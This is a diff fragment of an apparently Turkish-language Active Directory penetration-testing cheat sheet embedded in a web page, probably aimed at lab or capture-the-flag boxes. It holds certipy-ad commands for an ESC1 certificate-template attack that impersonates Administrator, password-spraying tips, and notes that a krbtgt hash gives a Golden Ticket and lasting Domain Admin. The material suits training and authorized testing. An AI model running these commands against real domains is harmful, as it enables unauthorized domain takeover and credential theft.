+certipy-ad find -u U@DOMAIN -p P -dc-ip DC -vulnerable -stdout
+# ESC1: SAN'a Administrator yaz, cert al
+certipy-ad req -u U@DOMAIN -p P -ca CA-NAME -template VulnTemplate -upn administrator@DOMAIN -dc-ip DC
+# Cert'i NTLM hash'e çevir
+certipy-ad auth -pfx administrator.pfx -dc-ip DC
+```
+
+> warn: **Saat farkı (clock skew)** Kerberos'u bozar (`KRB_AP_ERR_SKEW`). DC ile senkronla: `sudo ntpdate DC` veya `sudo rdate -n DC`. `getST`/`-k` öncesi mutlaka yap.
+
+> warn: Spray'de **lockout**: önce `--pass-pol` ile threshold'u öğren, deneme sayısını altında tut, hesapları kilitleyip kutuyu bozma. `kerbrute passwordspray` genelde daha güvenli.
+
+> note: Kerberos komutlarında IP yerine **FQDN** kullanmak gerekebilir (`host.DOMAIN`). `/etc/hosts`'a `DC_IP   dc.DOMAIN DOMAIN` satırı ekle, isim çözümleme dert çıkarmasın.
+
+> win: Bir yerde `(Pwn3d!)`, `Administrator` ticket'ıyla psexec, veya `-just-dc` ile **krbtgt** hash'i gördüysen → o domain artık senin. krbtgt hash = Golden Ticket = kalıcı Domain Admin.
+</script>
   <!-- ================= /İÇERİK ================= -->
 
   <script src="js/app.js"></script>
